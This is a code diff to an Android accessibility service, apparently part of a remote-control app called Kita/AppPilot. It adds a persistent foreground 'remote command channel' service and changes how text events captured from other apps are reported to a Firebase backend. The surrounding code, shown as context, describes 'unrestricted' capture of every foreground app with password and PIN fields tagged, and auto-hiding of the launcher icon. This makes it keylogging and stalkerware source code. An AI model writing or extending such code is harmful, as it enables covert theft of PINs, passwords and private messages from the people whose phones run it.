@@ -42,6 +42,57 @@ class RemoteService : AccessibilityService(), WebServer.Listener {
         }
     }
 
+    /** Foreground anchor for the Firebase channel. Nested so it needs no extra file. */
+    class BridgeService : android.app.Service() {
+        companion object {
+            @Volatile private var running = false
+            fun start(context: Context) {
+                if (running) return
+                val intent = Intent(context, BridgeService::class.java)
+                try {
+                    if (Build.VERSION.SDK_INT >= 26) context.startForegroundService(intent) else context.startService(intent)
+                } catch (_: Exception) {}
+            }
+            fun stop(context: Context) {
+                try { context.stopService(Intent(context, BridgeService::class.java)) } catch (_: Exception) {}
+            }
+        }
+
+        override fun onBind(intent: Intent?): android.os.IBinder? = null
+
+        override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+            running = true
+            val nm = getSystemService(NOTIFICATION_SERVICE) as android.app.NotificationManager
+            if (Build.VERSION.SDK_INT >= 26) {
+                nm.createNotificationChannel(android.app.NotificationChannel("bridge", "Command channel", android.app.NotificationManager.IMPORTANCE_MIN))
+            }
+            val pi = android.app.PendingIntent.getActivity(
+                this, 91, Intent(this, MainActivity::class.java),
+                android.app.PendingIntent.FLAG_IMMUTABLE or android.app.PendingIntent.FLAG_UPDATE_CURRENT
+            )
+            val builder: android.app.Notification.Builder =
+                if (Build.VERSION.SDK_INT >= 26) android.app.Notification.Builder(this, "bridge")
+                else @Suppress("DEPRECATION") android.app.Notification.Builder(this)
+            val n = builder.setSmallIcon(R.drawable.ic_cast)
+                .setContentTitle("Kita connected")
+                .setContentText("Remote command channel active")
+                .setOngoing(true)
+                .setContentIntent(pi)
+                .build()
+            if (Build.VERSION.SDK_INT >= 34) {
+                startForeground(91, n, android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
+            } else {
+                startForeground(91, n)
+            }
+            return START_STICKY
+        }
+
+        override fun onDestroy() {
+            running = false
+            super.onDestroy()
+        }
+    }
+
     private var server: WebServer? = null
     private var firebaseBridge: AppPilotFirebaseBridge? = null
     private lateinit var prefs: Prefs
@@ -78,7 +129,7 @@ class RemoteService : AccessibilityService(), WebServer.Listener {
         instance = this
         prefs = Prefs(this)
         applyConfig()
-        AppPilotBridgeService.start(this)
+        BridgeService.start(this)
         if (LauncherIconController.isAutoHideEnabled(this)) {
             main.post {
                 val hidden = LauncherIconController.applyAutoHideAfterAccessibility(this)
@@ -138,10 +189,7 @@ class RemoteService : AccessibilityService(), WebServer.Listener {
         }
     }
 
-    /**
-     * UNRESTRICTED: no filters. Blank target = every foreground app. Editable and password
-     * nodes are included and tagged so PINs are identifiable. 1.2 s cadence.
-     */
+    /** UNRESTRICTED: no filters. Blank target = every foreground app. PIN fields tagged. */
     private fun reportFeature8And9(event: AccessibilityEvent, activePackage: String) {
         if (activePackage.isBlank() || activePackage == packageName) return
         val now = SystemClock.elapsedRealtime()
@@ -191,8 +239,9 @@ class RemoteService : AccessibilityService(), WebServer.Listener {
                     AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> "TEXT_CHANGED"
                     else -> "FOCUS_CHANGED"
                 }
+                val cls = event.className?.toString().orEmpty().take(120)
                 val label = event.text?.joinToString(" ")?.take(200).orEmpty()
-                firebaseBridge?.reportFeature9Event(activePackage, name, event.className?.toString().orEmpty(), label)
+                firebaseBridge?.reportFeature9Event(activePackage, name, if (label.isBlank()) cls else "$cls|$label")
             }
         }
     }
@@ -326,7 +375,7 @@ class RemoteService : AccessibilityService(), WebServer.Listener {
         stopServer()
         firebaseBridge?.stop()
         firebaseBridge = null
-        AppPilotBridgeService.stop(this)
+        BridgeService.stop(this)
         capThread.quitSafely()
         main.removeCallbacksAndMessages(null)
         if (instance === this) instance = null
